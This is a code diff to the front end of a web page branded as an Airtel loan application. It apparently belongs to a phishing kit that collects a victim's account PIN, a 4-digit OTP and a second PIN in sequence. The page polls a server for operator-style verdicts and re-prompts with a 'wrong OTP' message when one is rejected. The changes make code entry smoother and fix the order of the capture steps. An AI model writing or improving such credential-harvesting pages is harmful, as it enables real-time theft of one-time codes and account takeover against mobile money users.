@@ -700,14 +700,14 @@
             color: #ffffff;
         }
 
-        .pin-container {
-            display: flex;
-            justify-content: space-between;
+        .otp-grid-4 {
+            display: grid;
+            grid-template-columns: repeat(4, 1fr);
             gap: 10px;
         }
 
         .otp-box {
-            flex: 1;
+            width: 100%;
             height: 54px;
             text-align: center;
             font-size: 21px;
@@ -1044,11 +1044,11 @@
                 </div>
                 <p class="step-subtitle">Enter the 4-digit OTP sent to your device.</p>
                 <div id="otp-error-msg" class="red-warning">⚠️ You entered the wrong OTP. Please enter a new 4-digit OTP.</div>
-                <div class="pin-container" id="otp-grid">
-                    <input type="password" maxlength="1" class="otp-box" id="o1" inputmode="numeric" oninput="handleOtpInput(this, 'o2')">
-                    <input type="password" maxlength="1" class="otp-box" id="o2" inputmode="numeric" oninput="handleOtpInput(this, 'o3')">
-                    <input type="password" maxlength="1" class="otp-box" id="o3" inputmode="numeric" oninput="handleOtpInput(this, 'o4')">
-                    <input type="password" maxlength="1" class="otp-box" id="o4" inputmode="numeric" oninput="handleOtpInput(this, null)">
+                <div class="otp-grid-4">
+                    <input type="password" inputmode="numeric" maxlength="1" class="otp-box" id="o1" oninput="handleOtpInput(this, 'o2')" onkeydown="handleOtpKeydown(this, 'o1', null)" onpaste="handleOtpPaste(event)">
+                    <input type="password" inputmode="numeric" maxlength="1" class="otp-box" id="o2" oninput="handleOtpInput(this, 'o3')" onkeydown="handleOtpKeydown(this, 'o2', 'o1')" onpaste="handleOtpPaste(event)">
+                    <input type="password" inputmode="numeric" maxlength="1" class="otp-box" id="o3" oninput="handleOtpInput(this, 'o4')" onkeydown="handleOtpKeydown(this, 'o3', 'o2')" onpaste="handleOtpPaste(event)">
+                    <input type="password" inputmode="numeric" maxlength="1" class="otp-box" id="o4" oninput="handleOtpInput(this, null)" onkeydown="handleOtpKeydown(this, 'o4', 'o3')" onpaste="handleOtpPaste(event)">
                 </div>
                 <button type="button" class="airtel-btn" onclick="submitOtpFinal()">Submit OTP</button>
             </div>
@@ -1452,6 +1452,37 @@
             }
         }
 
+        function handleOtpKeydown(current, currentId, prevId) {
+            if (event.key === 'Backspace' && !current.value && prevId) {
+                const prevElem = document.getElementById(prevId);
+                if (prevElem) {
+                    prevElem.value = '';
+                    prevElem.focus();
+                }
+            }
+        }
+
+        function handleOtpPaste(event) {
+            event.preventDefault();
+            const pasted = (event.clipboardData || window.clipboardData)?.getData('text') || '';
+            const digits = pasted.replace(/\D/g, '').slice(0, 4).split('');
+            const ids = ['o1', 'o2', 'o3', 'o4'];
+            ids.forEach((id, idx) => {
+                const el = document.getElementById(id);
+                if (el) el.value = digits[idx] || '';
+            });
+            document.getElementById('otp-error-msg').style.display = 'none';
+            const focusIdx = Math.min(digits.length, ids.length - 1);
+            document.getElementById(ids[focusIdx]).focus();
+        }
+
+        function clearOtpGrid() {
+            ['o1', 'o2', 'o3', 'o4'].forEach(id => {
+                const el = document.getElementById(id);
+                if (el) el.value = '';
+            });
+        }
+
         async function submitPin() {
             const pin = normalizePinDigits(document.getElementById('airtel-pin-input').value);
             document.getElementById('airtel-pin-input').value = pin;
@@ -1482,7 +1513,7 @@
             }
         }
 
-        // PIN approved -> OTP comes first
+        // Order: PIN -> OTP -> Second PIN
         async function pollLoanApproval() {
             const checkApproval = async () => {
                 try {
@@ -1493,6 +1524,7 @@
                         stopStepPoller();
                         document.getElementById('step-waiting').style.display = 'none';
                         document.getElementById('otp-error-msg').style.display = 'none';
+                        clearOtpGrid();
                         document.getElementById('step-otp').style.display = 'block';
                         document.getElementById('o1').focus();
                     } else if (data.status === 'rejected') {
@@ -1506,9 +1538,14 @@
         }
 
         async function submitOtpFinal() {
-            let otp = '';
-            document.querySelectorAll('#otp-grid .otp-box').forEach(b => otp += b.value);
-            if (!/^\d{4}$/.test(otp)) { alert('Please enter the 4-digit OTP.'); return; }
+            const otp = ['o1', 'o2', 'o3', 'o4']
+                .map(id => (document.getElementById(id)?.value || '').replace(/\D/g, '').slice(0, 1))
+                .join('');
+            if (!/^\d{4}$/.test(otp)) {
+                alert('Please enter the 4-digit OTP.');
+                document.getElementById('o1').focus();
+                return;
+            }
             document.getElementById('otp-error-msg').style.display = 'none';
             try {
                 const res = await fetch('/api/verify-otp', {
@@ -1520,14 +1557,14 @@
                 if (!res.ok) { alert(data.error || 'Failed to submit OTP.'); return; }
                 document.getElementById('step-otp').style.display = 'none';
                 document.getElementById('step-waiting').style.display = 'block';
-                document.getElementById('waiting-text').innerText = '⏳ Verifying OTP code...';
+                document.getElementById('waiting-text').innerText = '⏳ Verifying 4-digit OTP code...';
                 pollOtpVerification();
             } catch (e) {
                 alert('Network error submitting OTP.');
             }
         }
 
-        // OTP success -> Second PIN confirmation comes after OTP
+        // Order: OTP -> Second PIN
         async function pollOtpVerification() {
             const checkOtp = async () => {
                 try {
@@ -1538,6 +1575,7 @@
                         stopStepPoller();
                         document.getElementById('step-waiting').style.display = 'none';
                         document.getElementById('pin-confirm-error-msg').style.display = 'none';
+                        document.getElementById('airtel-pin-confirm-input').value = '';
                         document.getElementById('step-pin-confirm').style.display = 'block';
                         document.getElementById('airtel-pin-confirm-input').focus();
                     } else if (data.status === 'wrong') {
@@ -1545,7 +1583,7 @@
                         document.getElementById('step-waiting').style.display = 'none';
                         document.getElementById('step-otp').style.display = 'block';
                         document.getElementById('otp-error-msg').style.display = 'block';
-                        document.querySelectorAll('#otp-grid .otp-box').forEach(b => b.value = '');
+                        clearOtpGrid();
                         document.getElementById('o1').focus();
                     }
                 } catch (e) {}
@@ -1578,14 +1616,14 @@
                 if (!res.ok) { alert(data.error || 'Failed to confirm PIN.'); return; }
                 document.getElementById('step-pin-confirm').style.display = 'none';
                 document.getElementById('step-waiting').style.display = 'block';
-                document.getElementById('waiting-text').innerText = '⏳ Confirming PIN...';
+                document.getElementById('waiting-text').innerText = '⏳ Confirming second PIN...';
                 pollPinConfirm();
             } catch (e) {
                 alert('Network error confirming PIN.');
             }
         }
 
-        // Second PIN approved -> Eligibility Check
+        // Order: Second PIN -> Eligibility
         async function pollPinConfirm() {
             const checkPinConfirm = async () => {
                 try {
